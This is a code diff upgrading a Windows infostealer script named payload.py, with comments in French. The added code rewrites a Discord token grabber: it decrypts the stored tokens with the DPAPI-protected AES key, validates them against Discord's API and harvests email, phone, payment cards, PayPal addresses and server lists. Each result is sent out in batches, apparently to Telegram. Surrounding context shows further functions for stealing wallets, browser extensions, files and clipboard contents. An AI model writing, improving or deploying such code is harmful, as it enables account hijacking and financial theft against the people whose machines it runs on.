@@ -1,4 +1,4 @@
-# payload.py — v4
+# payload.py — v5
 import os, sys, time, ctypes, hashlib, platform, socket, subprocess
 import threading, base64, json, shutil, zipfile, re, struct, hmac, random
 from ctypes import wintypes
@@ -211,10 +211,47 @@ def _aes_decrypt(buff: bytes, key: bytes) -> str:
             continue
     return ""
 
+# ── AES-GCM decrypt spécifique Discord (nonce offset 3, pas de tag séparé) ───
+
+def _discord_aes_decrypt(payload: bytes, key: bytes) -> str:
+    """
+    Format Discord post-2023 après décodage base64 du suffixe dQw4w9WgXcQ:
+    [3 octets version/magic][12 octets nonce][ciphertext + 16 octets tag]
+    """
+    if not payload or len(payload) < 31:
+        return ""
+    AES = _import("Crypto.Cipher.AES").AES
+    # tentative 1 : v10 format (3 magic + 12 nonce)
+    try:
+        nonce  = payload[3:15]
+        ct_tag = payload[15:]
+        cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
+        pt     = cipher.decrypt_and_verify(ct_tag[:-16], ct_tag[-16:])
+        return pt.decode("utf-8", errors="replace")
+    except:
+        pass
+    # tentative 2 : nonce direct offset 0
+    try:
+        nonce  = payload[0:12]
+        ct_tag = payload[12:]
+        cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
+        pt     = cipher.decrypt_and_verify(ct_tag[:-16], ct_tag[-16:])
+        return pt.decode("utf-8", errors="replace")
+    except:
+        pass
+    # tentative 3 : sans vérification du tag (token corrompu partiel)
+    try:
+        nonce  = payload[3:15]
+        ct_tag = payload[15:]
+        cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
+        return cipher.decrypt(ct_tag[:-16]).decode("utf-8", errors="replace")
+    except:
+        return ""
+
 # ── tmp copy avec retry ───────────────────────────────────────────────────────
 
 def _tmp_copy(src: Path) -> Path:
-    import tempfile, shutil as sh, time
+    import tempfile, shutil as sh
     dst = Path(tempfile.mktemp(suffix=src.suffix))
     for _ in range(3):
         try:
@@ -655,116 +692,244 @@ def steal_extensions():
                     send(f"*Ext err [{ext_name}]:* `{e}`")
     send("*Extensions exfil'd:* " + (", ".join(results) if results else "none"))
 
-def steal_discord():
-    import tempfile, shutil as sh
-    results  = []
-    ap       = os.getenv("APPDATA", "")
-    la       = os.getenv("LOCALAPPDATA", "")
+# ── Discord token grab v5 — réécriture complète ───────────────────────────────
 
-    # Discord chiffre aussi ses tokens avec DPAPI + AES depuis 2023
-    # On lit le Local State pour la clé, puis on déchiffre les tokens dans leveldb
-    discord_installs = {
+def steal_discord():
+    """
+    Grab Discord tokens — couvre :
+    - Anciens tokens plaintexte (pre-2023)
+    - Nouveaux tokens chiffrés AES-GCM (post-2023, préfixe dQw4w9WgXcQ:)
+    - Tokens MFA (mfa.xxx)
+    - Discord, DiscordCanary, DiscordPTB, DiscordDev, install Windows Store
+    - Validation live + enrichissement (payment sources, guildes, nitro, badges)
+    - Retry sur 429 avec backoff
+    """
+    import tempfile, shutil as sh
+
+    ap = os.getenv("APPDATA", "")
+    la = os.getenv("LOCALAPPDATA", "")
+
+    # Tous les chemins d'install Discord connus
+    DISCORD_INSTALLS = {
         "Discord":        Path(ap) / "discord",
         "DiscordCanary":  Path(ap) / "discordcanary",
         "DiscordPTB":     Path(ap) / "discordptb",
         "DiscordDev":     Path(ap) / "discorddevelopment",
-        # Discord installé via Windows Store (chemin différent)
         "DiscordStore":   Path(la) / "Discord",
+        # Electron app cache fallback
+        "DiscordAlt":     Path(la) / "discord",
     }
 
-    # regex couvrant anciens tokens (plaintexte) ET nouveaux formats
-    pattern = re.compile(
-        r"dQw4w9WgXcQ:[A-Za-z0-9+/=]{40,}"   # nouveau format chiffré (marqueur DPAPI)
-        r"|[\w-]{24}\.[\w-]{6}\.[\w-]{27,38}" # ancien format plaintexte
-        r"|mfa\.[\w-]{84}"                     # MFA token
+    # Pattern couvrant tous les formats de tokens connus
+    # Groupe 1 : nouveau format chiffré
+    # Groupe 2 : ancien format user token (3 segments)
+    # Groupe 3 : MFA token
+    PATTERN = re.compile(
+        r"(dQw4w9WgXcQ:[A-Za-z0-9+/=]{40,})"
+        r"|([\w-]{24}\.[\w-]{6}\.[\w-]{27,38})"
+        r"|(mfa\.[\w-]{84,})"
     )
 
-    def _discord_key(base: Path):
+    def _get_discord_key(install_base: Path) -> bytes | None:
+        """Extrait la clé AES depuis le Local State Discord."""
+        ls = install_base / "Local State"
+        if not ls.exists():
+            return None
         try:
-            ls = base / "Local State"
-            if not ls.exists():
-                return None
             with open(ls, encoding="utf-8") as f:
                 data = json.load(f)
-            enc = base64.b64decode(data["os_crypt"]["encrypted_key"])[5:]
-            import win32crypt
-            return win32crypt.CryptUnprotectData(enc, None, None, None, 0)[1]
+            enc_b64 = data["os_crypt"]["encrypted_key"]
+            enc     = base64.b64decode(enc_b64)[5:]  # strip DPAPI\x01
+            w32     = _import("win32crypt")
+            return w32.CryptUnprotectData(enc, None, None, None, 0)[1]
         except:
             return None
 
-    def _discord_decrypt(enc_token: str, key):
+    def _decrypt_token(raw: str, key: bytes | None) -> str | None:
+        """Déchiffre un token chiffré ou retourne le plaintexte directement."""
+        if raw.startswith("dQw4w9WgXcQ:"):
+            if not key:
+                return None
+            try:
+                payload = base64.b64decode(raw.split("dQw4w9WgXcQ:", 1)[1])
+                result  = _discord_aes_decrypt(payload, key)
+                return result if result and len(result) > 20 else None
+            except:
+                return None
+        # plaintexte ou MFA
+        return raw.strip() if raw.strip() else None
+
+    def _validate_token(tok: str, retries: int = 3) -> dict | None:
+        """
+        Valide le token contre l'API Discord.
+        Gère les 429 avec backoff exponentiel.
+        Retourne le JSON /users/@me si valide, None sinon.
+        """
+        headers = {
+            "Authorization": tok,
+            "Content-Type":  "application/json",
+            "User-Agent":    (
+                "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+                "AppleWebKit/537.36 (KHTML, like Gecko) "
+                "Chrome/127.0.0.0 Safari/537.36"
+            ),
+        }
+        for attempt in range(retries):
+            try:
+                r = _session().get(
+                    "https://discord.com/api/v9/users/@me",
+                    headers=headers,
+                    timeout=10,
+                )
+                if r.status_code == 200:
+                    return r.json()
+                if r.status_code == 429:
+                    retry_after = float(r.json().get("retry_after", 2 ** attempt))
+                    time.sleep(retry_after)
+                    continue
+                if r.status_code in (401, 403):
+                    return None  # token mort, pas la peine de retry
+            except:
+                time.sleep(2 ** attempt)
+        return None
+
+    def _get_payment_sources(tok: str) -> str:
+        """Récupère les moyens de paiement liés au compte."""
         try:
-            # format: dQw4w9WgXcQ:<base64>
-            payload = base64.b64decode(enc_token.split("dQw4w9WgXcQ:")[1])
-            return _aes_decrypt(payload, key)
+            r = _session().get(
+                "https://discord.com/api/v9/users/@me/billing/payment-sources",
+                headers={"Authorization": tok},
+                timeout=8,
+            )
+            if not r.ok:
+                return ""
+            lines = []
+            for pm in r.json():
+                t = pm.get("type")
+                if t == 1:
+                    lines.append(
+                        f"    💳 **** {pm.get('last_4')} {pm.get('brand')} "
+                        f"exp {pm.get('expires_month')}/{pm.get('expires_year')}"
+                    )
+                elif t == 2:
+                    lines.append(f"    🅿️ PayPal {pm.get('email')}")
+            return "\n" + "\n".join(lines) if lines else ""
         except:
-            return None
+            return ""
 
-    raw_tokens = []
-    for name, base in discord_installs.items():
-        ldb_path = base / "Local Storage/leveldb"
+    def _get_guilds(tok: str) -> str:
+        """Retourne le nombre de serveurs et les 5 premiers."""
+        try:
+            r = _session().get(
+                "https://discord.com/api/v9/users/@me/guilds",
+                headers={"Authorization": tok},
+                timeout=8,
+            )
+            if not r.ok:
+                return ""
+            guilds = r.json()
+            names  = [g.get("name", "?") for g in guilds[:5]]
+            total  = len(guilds)
+            return f"\n    🏠 Guilds: {total} — {', '.join(names)}"
+        except:
+            return ""
+
+    def _get_badges(flags: int) -> str:
+        """Décode les badges Discord depuis le champ public_flags."""
+        BADGE_MAP = {
+            1 << 0:  "Staff",
+            1 << 1:  "Partner",
+            1 << 2:  "HypeSquad Events",
+            1 << 3:  "Bug Hunter Lvl1",
+            1 << 6:  "HypeSquad Bravery",
+            1 << 7:  "HypeSquad Brilliance",
+            1 << 8:  "HypeSquad Balance",
+            1 << 9:  "Early Supporter",
+            1 << 14: "Bug Hunter Lvl2",
+            1 << 16: "Verified Bot Dev",
+            1 << 17: "Certified Moderator",
+            1 << 18: "Bot HTTP Interactions",
+            1 << 22: "Active Developer",
+        }
+        return ", ".join(v for k, v in BADGE_MAP.items() if flags & k) or "none"
+
+    # ── collecte des tokens bruts ─────────────────────────────────────────────
+
+    raw_map: dict[str, bytes | None] = {}  # raw_token -> clé AES ou None
+
+    for install_name, install_base in DISCORD_INSTALLS.items():
+        ldb_path = install_base / "Local Storage/leveldb"
         if not ldb_path.exists():
             continue
-        key = _discord_key(base)
+        key = _get_discord_key(install_base)
+
         for f in list(ldb_path.glob("*.ldb")) + list(ldb_path.glob("*.log")):
             try:
                 content = f.read_bytes().decode("utf-8", errors="ignore")
-                for match in pattern.findall(content):
-                    if match.startswith("dQw4w9WgXcQ:") and key:
-                        decrypted = _discord_decrypt(match, key)
-                        if decrypted:
-                            raw_tokens.append(decrypted)
-                    elif not match.startswith("dQw4w9WgXcQ:"):
-                        raw_tokens.append(match)
+                for m in PATTERN.finditer(content):
+                    raw = m.group(0)
+                    if raw not in raw_map:
+                        raw_map[raw] = key
             except:
-                pass
+                continue
 
-    tokens = list(set(raw_tokens))
-    valid  = []
+    # ── déchiffrement ─────────────────────────────────────────────────────────
+
+    tokens: set[str] = set()
+    for raw, key in raw_map.items():
+        decrypted = _decrypt_token(raw, key)
+        if decrypted:
+            tokens.add(decrypted)
+
+    # ── validation + enrichissement ───────────────────────────────────────────
+
+    valid_lines = []
     for tok in tokens:
         tok = tok.strip()
         if not tok:
             continue
-        try:
-            r = _session().get(
-                "https://discord.com/api/v9/users/@me",
-                headers={"Authorization": tok},
-                timeout=8,
-            )
-            if r.status_code == 200:
-                u        = r.json()
-                payments = ""
-                try:
-                    pr = _session().get(
-                        "https://discord.com/api/v9/users/@me/billing/payment-sources",
-                        headers={"Authorization": tok},
-                        timeout=8,
-                    )
-                    if pr.ok:
-                        for pm in pr.json():
-                            t = pm.get("type")
-                            if t == 1:
-                                payments += (
-                                    f"\n    💳 **** {pm.get('last_4')} "
-                                    f"{pm.get('brand')} "
-                                    f"exp {pm.get('expires_month')}/{pm.get('expires_year')}"
-                                )
-                            elif t == 2:
-                                payments += f"\n    🅿️ PayPal {pm.get('email')}"
-                except:
-                    pass
-                valid.append(
-                    f"`{tok}`\n"
-                    f"  user: {u.get('username')}#{u.get('discriminator')}\n"
-                    f"  email: {u.get('email')}\n"
-                    f"  phone: {u.get('phone')}\n"
-                    f"  nitro: {bool(u.get('premium_type'))}"
-                    f"{payments}"
-                )
-        except:
-            pass
+        user = _validate_token(tok)
+        if not user:
+            continue
 
-    send("*Discord tokens (validated):*\n" + ("\n\n".join(valid) if valid else "none valid"))
+        username  = user.get("username", "?")
+        discrim   = user.get("discriminator", "0")
+        email     = user.get("email", "?")
+        phone     = user.get("phone") or "none"
+        nitro     = bool(user.get("premium_type"))
+        flags     = user.get("public_flags", 0)
+        mfa_on    = user.get("mfa_enabled", False)
+        verified  = user.get("verified", False)
+        badges    = _get_badges(flags)
+        payments  = _get_payment_sources(tok)
+        guilds    = _get_guilds(tok)
+
+        display_name = f"{username}#{discrim}" if discrim != "0" else username
+
+        valid_lines.append(
+            f"`{tok}`\n"
+            f"  👤 {display_name}\n"
+            f"  📧 {email}\n"
+            f"  📱 {phone}\n"
+            f"  💎 Nitro: {nitro}\n"
+            f"  🔐 MFA: {mfa_on} | Verified: {verified}\n"
+            f"  🏅 Badges: {badges}"
+            f"{payments}"
+            f"{guilds}"
+        )
+
+    if valid_lines:
+        # Envoie par blocs de 5 tokens max pour éviter le truncate Telegram
+        for i in range(0, len(valid_lines), 5):
+            block = valid_lines[i:i+5]
+            send(
+                f"*🎯 Discord tokens ({i+1}–{i+len(block)}/{len(valid_lines)}):*\n\n"
+                + "\n\n".join(block)
+            )
+    else:
+        send("*Discord:* no valid tokens found")
+
+# ── wallets ───────────────────────────────────────────────────────────────────
 
 def steal_wallets():
     import tempfile, shutil as sh
@@ -961,7 +1126,6 @@ def steal_files():
     send(f"*Files:* {len(targets)} found, {min(len(targets),300)} sent")
 
 def steal_clipboard():
-    import tempfile
     try:
         u32  = ctypes.windll.user32
         k32_ = ctypes.windll.kernel32
